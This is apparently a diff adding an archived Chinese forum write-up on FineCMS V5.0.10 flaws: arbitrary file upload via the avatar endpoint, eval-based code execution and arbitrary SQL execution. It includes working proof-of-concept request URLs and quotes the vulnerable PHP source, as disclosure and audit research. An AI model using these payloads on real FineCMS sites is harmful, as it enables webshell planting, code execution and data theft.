@@ -1,0 +1,441 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>FineCMS V5.0.10 任意文件上传&amp;&amp;任意代码执行&amp;&amp;任意SQL语句执行</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>FineCMS V5.0.10 任意文件上传&amp;&amp;任意代码执行&amp;&amp;任意SQL语句执行</h1>
+
+<div class="meta">
+
+作者：p0sec
+
+<br>
+
+发布时间：2017-08-13 22:58:19
+
+<br>
+
+浏览：23004
+
+&nbsp;&nbsp;
+
+评论：25
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">FineCMS V5.0.10 任意文件上传&amp;&amp;任意代码执行&amp;&amp;任意SQL语句执行</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2017-08-13 22:58:19</span>
+<span class="meta_comments"><a href="articles-41630.html#comments">25</a></span>
+                        <span class="meta_author"><a href="members-profile-11146.html" title="p0sec" rel="author" class="article-meta-data"><i class="fa fa-user"></i>p0sec</a></span>
+                        <span class="meta_eyes">23004</span>
+                        <span class="meta_thumbs_up">3</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="markdown-body"><p>首发到个人博客了:<a href="https://www.t00ls.com/link.html?url=http%3A%2F%2Fp0sec.net%2Findex.php%2Farchives%2F109%2F" target="_blank">http://p0sec.net/index.php/archives/109/</a></p>
+<p>V5.0.10 版本，官方已经升级到 V5.0.11。自从v5发布以来简直各种爆洞，感觉升级到11后修补了大部分漏洞，仍在审计中。。</p>
+<h2>0x1 Payload</h2>
+<h3>0x11 任意文件上传</h3>
+<p>注册个用户，修改头像，选择一张图片马：  </p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1709/17091519157bf5c9235472e122.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1709/17091519157bf5c9235472e122.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>抓包，修改post中tx参数中的jpg为php： </p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1709/1709151915acced39127733448.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1709/1709151915acced39127733448.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>getshell： </p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1709/170915191596cc4a7feab5f0e9.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1709/170915191596cc4a7feab5f0e9.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>目录中的1位用户id，稍微爆破一下即可。
+PS：谢谢大佬们提醒，这个uid可以直接在cookie中看到</p>
+<h3>0x12 任意代码执行</h3>
+<p><code>index.php?c=api&amp;m=data2&amp;auth=e174c30q733kceb0r4kkh5m8u3p1jnh6&amp;param=action=cache%20name=MEMBER.1'];phpinfo();$a=['1</code></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1709/170915191536a1156a887e2db5.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1709/170915191536a1156a887e2db5.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>其中auth为：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1709/1709151915fb0ecc48b3ecb026.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1709/1709151915fb0ecc48b3ecb026.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p><code>24b16fede9a67c9251d3e7c7161c83ac</code>的md5值</p>
+<h3>0x13 任意SQL语句执行</h3>
+<p><code>index.php?c=api&amp;m=data2&amp;auth=50ce0d2401ce4802751739552c8e4467&amp;param=action=sql%20sql='select%20user();'</code></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1709/17091519151d15fc36b2a6e8c8.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1709/17091519151d15fc36b2a6e8c8.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>auth值同上</p>
+<h2>0x2 代码分析</h2>
+<h3>0x21 任意文件上传</h3>
+<p>/finecms/dayrui/controllers/member/Account.php 177~244</p>
+<pre><code>/**
+ *  上传头像处理
+ *  传入头像压缩包，解压到指定文件夹后删除非图片文件
+ */
+public function upload() {
+
+    // 创建图片存储文件夹
+    $dir = SYS_UPLOAD_PATH.'/member/'.$this-&gt;uid.'/';
+    @dr_dir_delete($dir);
+    !is_dir($dir) &amp;&amp; dr_mkdirs($dir);
+
+    if ($_POST['tx']) {
+        $file = str_replace(' ', '+', $_POST['tx']);
+        if (preg_match('/^(data:\s*image\/(\w+);base64,)/', $file, $result)){
+            $new_file = $dir.'0x0.'.$result[2];
+            if (!@file_put_contents($new_file, base64_decode(str_replace($result[1], '', $file)))) {
+                exit(dr_json(0, '目录权限不足或磁盘已满'));
+            } else {
+                $this-&gt;load-&gt;library('image_lib');
+                $config['create_thumb'] = TRUE;
+                $config['thumb_marker'] = '';
+                $config['maintain_ratio'] = FALSE;
+                $config['source_image'] = $new_file;
+                foreach (array(30, 45, 90, 180) as $a) {
+                    $config['width'] = $config['height'] = $a;
+                    $config['new_image'] = $dir.$a.'x'.$a.'.'.$result[2];
+                    $this-&gt;image_lib-&gt;initialize($config);
+                    if (!$this-&gt;image_lib-&gt;resize()) {
+                        exit(dr_json(0, '上传错误：'.$this-&gt;image_lib-&gt;display_errors()));
+                        break;
+                    }
+                }
+                list($width, $height, $type, $attr) = getimagesize($dir.'45x45.'.$result[2]);
+                !$type &amp;&amp; exit(dr_json(0, '图片字符串不规范'));
+            }
+        } else {
+
+            exit(dr_json(0, '图片字符串不规范'));
+        }
+    } else {
+        exit(dr_json(0, '图片不存在'));
+    }
+
+// 上传图片到服务器
+    if (defined('UCSSO_API')) {
+        $rt = ucsso_avatar($this-&gt;uid, file_get_contents($dir.'90x90.jpg'));
+        !$rt['code'] &amp;&amp; $this-&gt;_json(0, fc_lang('通信失败：%s', $rt['msg']));
+    }
+
+
+    exit('1');
+}</code></pre>
+<p>不用多解释了，直接任意文件上传。。</p>
+<h3>0x22 任意代码执行&amp;&amp;任意SQL语句执行</h3>
+<p>先说一下auth：<br>
+config.php<br>
+<code>$config['sess_cookie_name']= $site['SYS_KEY'].'_ci_session';</code></p>
+<p>/finecms/dayrui/controllers/Api.php</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1709/1709151915c5f19d045ca544af.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1709/1709151915c5f19d045ca544af.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>直接可以再cookie中获取。</p>
+<p>问题其实都出在了<code>data2()</code>这一个函数</p>
+<p>/finecms/dayrui/controllers/Api.php</p>
+<pre><code>/**
+ * 自定义数据调用（新版本）
+ */
+public function data2() {
+
+    $data = array();
+
+    // 安全码认证
+    $auth = $this-&gt;input-&gt;get('auth', true);
+    if ($auth != md5(SYS_KEY)) {
+        // 授权认证码不正确
+        $data = array('msg' =&gt; '授权认证码不正确', 'code' =&gt; 0);
+    } else {
+        // 解析数据
+        $cache = '';
+        $param = $this-&gt;input-&gt;get('param');
+        if (isset($param['cache']) &amp;&amp; $param['cache']) {
+            $cache = md5(dr_array2string($param));
+            $data = $this-&gt;get_cache_data($cache);
+        }
+        if (!$data) {
+
+            // list数据查询
+            $data = $this-&gt;template-&gt;list_tag($param);
+            $data['code'] = $data['error'] ? 0 : 1;
+            unset($data['sql'], $data['pages']);
+
+            // 缓存数据
+            $cache &amp;&amp; $this-&gt;set_cache_data($cache, $data, $param['cache']);
+        }
+    }
+
+    // 接收参数
+    $format = $this-&gt;input-&gt;get('format');
+    $function = $this-&gt;input-&gt;get('function');
+    if ($function) {
+        if (!function_exists($function)) {
+            $data = array('msg' =&gt; fc_lang('自定义函数'.$function.'不存在'), 'code' =&gt; 0);
+        } else {
+            $data = $function($data);
+        }
+    }
+
+    // 页面输出
+    if ($format == 'php') {
+        print_r($data);
+    } elseif ($format == 'jsonp') {
+        // 自定义返回名称
+        echo $this-&gt;input-&gt;get('callback', TRUE).'('.$this-&gt;callback_json($data).')';
+    } else {
+        // 自定义返回名称
+        echo $this-&gt;callback_json($data);
+    }
+    exit;
+}</code></pre>
+<p>为什么说出在了这一个函数，因为通过这个函数可以调用到其他敏感函数，本来系统封装的函数不是给用户使用的。</p>
+<p>可以看到，传入的参数直接进了<code>$data = $this-&gt;template-&gt;list_tag($param);</code>，这个函数里有什么，来截一部分：</p>
+<p>/finecms/dayrui/libraries/Template.php</p>
+<pre><code>switch ($system['action']) {
+
+    case 'cache': // 系统缓存数据
+
+        if (!isset($param['name'])) {
+            return $this-&gt;_return($system['return'], 'name参数不存在');
+        }
+
+        $pos = strpos($param['name'], '.');
+        if ($pos !== FALSE) {
+            $_name = substr($param['name'], 0, $pos);
+            $_param = substr($param['name'], $pos + 1);
+        } else {
+            $_name = $param['name'];
+            $_param = NULL;
+        }
+
+        $cache = $this-&gt;_cache_var($_name, !$system['site'] ? SITE_ID : $system['site']);
+        if (!$cache) {
+            return $this-&gt;_return($system['return'], "缓存({$_name})不存在，请在后台更新缓存");
+        }
+
+        if ($_param) {
+            $data = array();
+            @eval('$data=$cache'.$this-&gt;_get_var($_param).';');
+            if (!$data) {
+                return $this-&gt;_return($system['return'], "缓存({$_name})参数不存在!!");
+            }
+        } else {
+            $data = $cache;
+        }
+
+        return $this-&gt;_return($system['return'], $data, '');
+        break;
+
+    ...
+
+    case 'sql': // 直接sql查询
+
+        if (preg_match('/sql=\'(.+)\'/sU', $_params, $sql)) {
+
+
+            // 数据源的选择
+            $db = $this-&gt;ci-&gt;db;
+
+            // 替换前缀
+            $sql = str_replace(
+                array('@#S', '@#'),
+                array($db-&gt;dbprefix.$system['site'], $db-&gt;dbprefix),
+                trim(urldecode($sql[1]))
+            );
+            if (stripos($sql, 'SELECT') !== 0) {
+                return $this-&gt;_return($system['return'], 'SQL语句只能是SELECT查询语句');
+            }
+
+            $total = 0;
+            $pages = '';
+
+            // 如存在分页条件才进行分页查询
+            if ($system['page'] &amp;&amp; $system['urlrule']) {
+                $page = max(1, (int)$_GET['page']);
+                $row = $this-&gt;_query(preg_replace('/select \* from/iUs', 'SELECT count(*) as c FROM', $sql), $system['site'], $system['cache'], FALSE);
+                $total = (int)$row['c'];
+                $pagesize = $system['pagesize'] ? $system['pagesize'] : 10;
+                // 没有数据时返回空
+                if (!$total) {
+                    return $this-&gt;_return($system['return'], '没有查询到内容', $sql, 0);
+                }
+                $sql.= ' LIMIT '.$pagesize * ($page - 1).','.$pagesize;
+                $pages = $this-&gt;_get_pagination(str_replace('[page]', '{page}', urldecode($system['urlrule'])), $pagesize, $total);
+            }
+
+            $data = $this-&gt;_query($sql, $system['site'], $system['cache']);
+            $fields = NULL;
+
+            if ($system['module']) {
+                $fields = $this-&gt;ci-&gt;module[$system['module']]['field']; // 模型主表的字段
+            }
+
+            if ($fields) {
+                // 缓存查询结果
+                $name = 'list-action-sql-'.md5($sql);
+                $cache = $this-&gt;ci-&gt;get_cache_data($name);
+                if (!$cache &amp;&amp; is_array($data)) {
+                    // 模型表的系统字段
+                    $fields['inputtime'] = array('fieldtype' =&gt; 'Date');
+                    $fields['updatetime'] = array('fieldtype' =&gt; 'Date');
+                    // 格式化显示自定义字段内容
+                    foreach ($data as $i =&gt; $t) {
+                        $data[$i] = $this-&gt;ci-&gt;field_format_value($fields, $t, 1);
+                    }
+                    //$cache = $this-&gt;ci-&gt;set_cache_data($name, $data, $system['cache']);
+                    $cache = $system['cache'] ? $this-&gt;ci-&gt;set_cache_data($name, $data, $system['cache']) : $data;
+                }
+                $data = $cache;
+            }
+            return $this-&gt;_return($system['return'], $data, $sql, $total, $pages, $pagesize);
+        } else {
+            return $this-&gt;_return($system['return'], '参数不正确，SQL语句必须用单引号包起来'); // 没有查询到内容
+        }
+        break;
+
+    ...
+}</code></pre>
+<p>任意SQL语句执行到这里就不用说了。  </p>
+<p>再说一下代码执行的构造</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1709/1709151915b894cf460045998b.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1709/1709151915b894cf460045998b.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>只需使<code>$cache</code>有返回值就可以执行eval()了了，看一下<code>_cache_var()</code>函数：</p>
+<pre><code>public function _cache_var($name, $site = SITE_ID) {
+
+    $data = NULL;
+    $name = strtoupper($name);
+
+    switch ($name) {
+        case 'MEMBER':
+            $data = $this-&gt;ci-&gt;get_cache('member');
+            break;
+        case 'URLRULE':
+            $data = $this-&gt;ci-&gt;get_cache('urlrule');
+            break;
+        case 'MODULE':
+            $data = $this-&gt;ci-&gt;get_cache('module');
+            break;
+        case 'CATEGORY':
+            $site = $site ? $site : SITE_ID;
+            $data = $this-&gt;ci-&gt;get_cache('category-'.$site);
+            break;
+        default:
+            $data = $this-&gt;ci-&gt;get_cache($name.'-'.$site);
+            break;
+    }
+
+    return $data;
+}</code></pre>
+<p>只需name等于其中的几个值就可以，接下来就是根据<code>_get_var()</code>函数构造payload了：</p>
+<pre><code>public function _get_var($param) {
+
+    $array = explode('.', $param);
+    if (!$array) {
+        return '';
+    }
+
+    $string = '';
+    foreach ($array as $var) {
+        $string.= '[';
+        if (strpos($var, '$') === 0) {
+            $string.= preg_replace('/\[(.+)\]/U', '[\'\\1\']', $var);
+        } elseif (preg_match('/[A-Z_]+/', $var)) {
+            $string.= ''.$var.'';
+        } else {
+            $string.= '\''.$var.'\'';
+        }
+        $string.= ']';
+    }
+
+    return $string;
+}</code></pre>
+<p>就两个正则，稍微构造下就OK了</p>
+<h2>0x3 其他</h2>
+<p>另外这个地方，利用任意SQL语句返回<code>$data</code>也能造成代码执行，不分析了。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1709/1709151915d59c48f75e0017d7.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1709/1709151915d59c48f75e0017d7.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>听说finecms都能申请cve了，早没看，简直是程序员开发出来给刷cve的==、</p>
+<p>自评TCV=1</p></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/11/46_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-11146.html"><span>p0sec</span></a><span class="posts">7篇文章</span><span class="posts">214篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
